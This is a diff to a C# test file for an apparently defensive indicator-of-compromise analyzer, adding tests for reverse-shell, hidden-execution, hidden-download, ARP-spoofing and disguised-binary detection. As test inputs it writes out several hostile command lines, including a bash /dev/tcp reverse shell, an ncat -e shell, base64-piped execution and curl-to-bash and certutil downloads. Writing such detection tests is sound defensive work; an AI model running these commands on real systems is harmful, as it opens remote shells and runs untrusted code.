@@ -117,7 +117,7 @@ public sealed class LiveIocAnalyzerTests
     [Fact]
     public async Task Persistence_entry_launching_from_an_evasion_path_is_High()
     {
-        var fact = new Fact(ModuleId, "Persistence", FactClassification.SystemContextMetric,
+        var fact = new Fact(ModuleId, "Persistence (Live Snapshot)", FactClassification.SystemContextMetric,
             new Dictionary<string, string?>
             {
                 ["type"] = "LaunchAgent",
@@ -141,7 +141,7 @@ public sealed class LiveIocAnalyzerTests
         Directory.CreateDirectory(dir);
         File.WriteAllText(Path.Combine(dir, "known-implants.txt"), "eviltool.sh\n");
 
-        var fact = new Fact(ModuleId, "Persistence", FactClassification.SystemContextMetric,
+        var fact = new Fact(ModuleId, "Persistence (Live Snapshot)", FactClassification.SystemContextMetric,
             new Dictionary<string, string?>
             {
                 ["type"] = "Cron",
@@ -163,7 +163,7 @@ public sealed class LiveIocAnalyzerTests
         Directory.CreateDirectory(dir);
         File.WriteAllText(Path.Combine(dir, "known-c2.txt"), "evil-c2.example\n");
 
-        var fact = new Fact(ModuleId, "Persistence", FactClassification.SystemContextMetric,
+        var fact = new Fact(ModuleId, "Persistence (Live Snapshot)", FactClassification.SystemContextMetric,
             new Dictionary<string, string?>
             {
                 ["type"] = "Shell Profile Hook",
@@ -304,7 +304,7 @@ public sealed class LiveIocAnalyzerTests
         var runningProc = ProcessSnapshotFact("/tmp/svhost2");
         var establishedC2 = NetworkFact(remote: "203.0.113.9:443", state: "ESTABLISHED");
         var evasionHeuristic = BinaryIntegrityFact("/tmp/plainscript", declaredExt: ".sh", headerSignature: "unrecognized");
-        var persistenceEvasion = new Fact(ModuleId, "Persistence", FactClassification.SystemContextMetric,
+        var persistenceEvasion = new Fact(ModuleId, "Persistence (Live Snapshot)", FactClassification.SystemContextMetric,
             new Dictionary<string, string?> { ["type"] = "Cron", ["name"] = "x", ["target"] = "/tmp/x", ["launch_dir"] = "/tmp" });
         var encryptorProc = ProcessSnapshotFact("/usr/local/bin/veracrypt");
 
@@ -390,6 +390,131 @@ public sealed class LiveIocAnalyzerTests
         Directory.CreateDirectory(dir);
         File.WriteAllText(Path.Combine(dir, fileName), string.Join('\n', lines));
     }
+
+    // ---- local behaviour heuristics: hidden exec/download, reverse shell, utility shadowing ----
+
+    [Theory]
+    // reverse shell — strong on its own, so High from one signal
+    [InlineData("target", "bash -i >& /dev/tcp/10.0.0.9/4444 0>&1", "reverse shell", Severity.High)]
+    [InlineData("target", "/usr/bin/ncat -e /bin/sh 198.51.100.7 9001", "reverse shell", Severity.High)]
+    // hidden execution
+    [InlineData("target", "echo cGF5bG9hZA== | base64 -d | sh", "hidden execution", Severity.High)]
+    [InlineData("target", "powershell.exe -nop -w hidden -enc SQBFAFgA", "hidden execution", Severity.High)]
+    // hidden download
+    [InlineData("target", "curl -fsSL http://198.51.100.7/x.sh | bash", "hidden download", Severity.High)]
+    [InlineData("target", "certutil.exe -urlcache -split -f http://198.51.100.7/a.exe", "hidden download", Severity.High)]
+    // utility shadowing — one weak signal on its own is Medium
+    [InlineData("hook_snippet_first_4kb", "export PATH=$PATH:.\nalias sudo='sudo -A'\n", "utility shadowing", Severity.Medium)]
+    public async Task Local_behaviour_rules_flag_persistence_commands_with_the_stated_severity(
+        string field, string value, string expectedCategory, Severity expectedSeverity)
+    {
+        var fact = new Fact(ModuleId, "Persistence (Live Snapshot)", FactClassification.SystemContextMetric,
+            new Dictionary<string, string?> { ["type"] = "Cron", ["name"] = "seeded", [field] = value });
+
+        var findings = await new LiveIocAnalyzer().AnalyzeAsync(Analysis(new List<Fact> { fact }, null), CancellationToken.None);
+
+        var finding = Assert.Single(findings, f => f.SubArtifact == "Suspicious Command Behaviour");
+        Assert.Equal(expectedSeverity, finding.Severity);
+        Assert.Contains(expectedCategory, finding.Fields["signals"]);
+    }
+
+    [Fact]
+    public async Task An_ordinary_persistence_entry_raises_no_behaviour_finding()
+    {
+        var fact = new Fact(ModuleId, "Persistence (Live Snapshot)", FactClassification.SystemContextMetric,
+            new Dictionary<string, string?>
+            {
+                ["type"] = "LaunchAgent",
+                ["name"] = "com.vendor.updater",
+                ["target"] = "/Library/Application Support/Vendor/Updater.app/Contents/MacOS/Updater",
+                ["hook_snippet_first_4kb"] = "export PATH=/usr/local/bin:$PATH\nexport EDITOR=vim\n",
+            });
+
+        var findings = await new LiveIocAnalyzer().AnalyzeAsync(Analysis(new List<Fact> { fact }, null), CancellationToken.None);
+
+        Assert.DoesNotContain(findings, f => f.SubArtifact == "Suspicious Command Behaviour");
+    }
+
+    // ---- Connected Devices: one MAC mapped to several IPs (ARP-spoofing shape) ----
+
+    [Fact]
+    public async Task One_mac_mapped_to_several_ips_is_flagged_and_placeholder_macs_are_not()
+    {
+        var facts = new List<Fact>
+        {
+            ArpFact("192.168.1.1", "aa:bb:cc:11:22:33"),
+            ArpFact("192.168.1.50", "aa:bb:cc:11:22:33"), // same NIC answering for two addresses
+            ArpFact("192.168.1.7", "de:ad:be:ef:00:01"),  // ordinary single-address device
+            ArpFact("192.168.1.90", "00:00:00:00:00:00"), // unresolved placeholder, shared by design
+            ArpFact("192.168.1.91", "00:00:00:00:00:00"),
+        };
+
+        var findings = await new LiveIocAnalyzer().AnalyzeAsync(Analysis(facts, null), CancellationToken.None);
+
+        var duplicate = Assert.Single(findings, f => f.SubArtifact == "Duplicate MAC Address");
+        Assert.Equal("aa:bb:cc:11:22:33", duplicate.Fields["mac"]);
+        Assert.Equal("2", duplicate.Fields["ip_count"]);
+        Assert.Equal(Severity.Medium, duplicate.Severity);
+    }
+
+    // ---- Binary Integrity: a declared executable extension its header contradicts ----
+
+    [Theory]
+    [InlineData(".exe", "ELF")]            // Windows extension, Linux binary
+    [InlineData(".exe", "unrecognized")]   // declares itself a PE with no MZ header at all
+    [InlineData(".dylib", "PE (MZ)")]
+    public async Task A_declared_executable_extension_its_header_contradicts_is_flagged(string ext, string header)
+    {
+        var fact = BinaryIntegrityFact($"/tmp/payload{ext}", declaredExt: ext, headerSignature: header);
+
+        var findings = await new LiveIocAnalyzer().AnalyzeAsync(Analysis(new List<Fact> { fact }, null), CancellationToken.None);
+
+        var finding = Assert.Single(findings);
+        Assert.Contains("requires a", finding.Fields["signals"]);
+    }
+
+    [Fact]
+    public async Task A_shell_script_without_a_recognized_header_is_not_treated_as_spoofed()
+    {
+        // ".sh" makes no promise about the first bytes — demanding one would flag every script.
+        var fact = BinaryIntegrityFact("/usr/local/bin/deploy.sh", declaredExt: ".sh", headerSignature: "unrecognized");
+
+        var findings = await new LiveIocAnalyzer().AnalyzeAsync(Analysis(new List<Fact> { fact }, null), CancellationToken.None);
+
+        Assert.DoesNotContain(findings, f => f.Fields.GetValueOrDefault("signals")?.Contains("requires a") == true);
+    }
+
+    [Theory]
+    // Real macOS/vendor binary names whose last dot-segment is a bundle-identifier or version
+    // fragment, not an extension. All five were flagged as disguised executables on a real host.
+    [InlineData("/System/Library/CoreServices/Dock.app/Contents/XPCServices/com.apple.dock.extra.xpc/Contents/MacOS/com.apple.dock.extra")]
+    [InlineData("/Users/x/.local/share/claude/versions/2.1.209")]
+    [InlineData("/Library/PrivilegedHelperTools/com.slatedigital.connect.privileged.helper.tool")]
+    [InlineData("/Library/PrivilegedHelperTools/com.adobe.acc.installer.v2")]
+    [InlineData("/Applications/Vendor.app/Contents/Resources/VendorMon_1.0")]
+    public async Task A_bundle_identifier_or_version_suffix_is_not_read_as_a_disguising_extension(string path)
+    {
+        var fact = BinaryIntegrityFact(path, headerSignature: "Mach-O 64-bit (LE)");
+
+        var findings = await new LiveIocAnalyzer().AnalyzeAsync(Analysis(new List<Fact> { fact }, null), CancellationToken.None);
+
+        Assert.Empty(findings);
+    }
+
+    [Fact]
+    public async Task An_executable_header_wearing_a_known_document_extension_is_still_flagged()
+    {
+        var fact = BinaryIntegrityFact("/Users/x/Downloads/invoice.pdf", headerSignature: "PE (MZ)");
+
+        var findings = await new LiveIocAnalyzer().AnalyzeAsync(Analysis(new List<Fact> { fact }, null), CancellationToken.None);
+
+        var finding = Assert.Single(findings);
+        Assert.Contains("does not match its declared extension", finding.Fields["signals"]);
+    }
+
+    private static Fact ArpFact(string ip, string mac) =>
+        new(ModuleId, "Connected Devices (ARP)", FactClassification.SystemContextMetric,
+            new Dictionary<string, string?> { ["ip"] = ip, ["mac"] = mac, ["manufacturer"] = null });
 
     private static Fact BinaryIntegrityFact(string path, string? sha256 = null, string? declaredExt = null, string? headerSignature = null) =>
         new(ModuleId, "Binary Integrity", FactClassification.SystemContextMetric,
